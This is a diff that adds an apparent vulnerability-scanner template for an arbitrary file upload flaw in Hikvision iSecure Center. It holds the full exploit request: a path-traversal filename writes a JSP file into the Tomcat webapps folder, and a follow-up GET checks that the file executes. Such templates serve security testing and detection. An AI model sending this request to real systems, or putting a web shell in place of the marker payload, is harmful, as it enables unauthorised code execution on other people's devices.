@@ -1,0 +1,57 @@
+id: hikvision-js-files-upload
+name: Hikvision iSecure Center - File Upload
+author: Xc1Ym
+severity: critical
+description: THikvision iSecure Center /center/api/files;.js has an arbitrary file upload vulnerability
+tags:
+- fileupload
+- iot
+- hikvision
+- intrusive
+- vuln
+- nuclei
+references:
+- https://zhuanlan.zhihu.com/p/639514473
+- https://mp.weixin.qq.com/s/DR9xbwnrpg6YYSTw5pIAhw
+- https://github.com/zan8in/afrog/blob/main/v2/pocs/afrog-pocs/vulnerability/hikvision-files-upload.yaml
+info:
+  imported-from: nuclei
+variables:
+  filename: lhYM3d
+  payload: ashhIp
+  print: <%out.print("ashhIp");%>
+requests:
+- raw:
+  - 'POST /center/api/files;.js HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: multipart/form-data; boundary=----WebKitFormBoundarygcflwtei
+
+    User-Agent: Mozilla/5.0 (Windows NT 6.3; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/41.0.2226.0 Safari/537.36
+
+
+    ------WebKitFormBoundarygcflwtei
+
+    Content-Disposition: form-data; name="upload";filename="../../../../../bin/tomcat/apache-tomcat/webapps/clusterMgr/lhYM3d.jsp"
+
+    Content-Type:image/jpeg
+
+
+    <%out.print("ashhIp");%>
+
+    ------WebKitFormBoundarygcflwtei--'
+  - 'GET /clusterMgr/lhYM3d.jsp;.js HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code_2 == 200
+    - contains(body_2, "ashhIp")
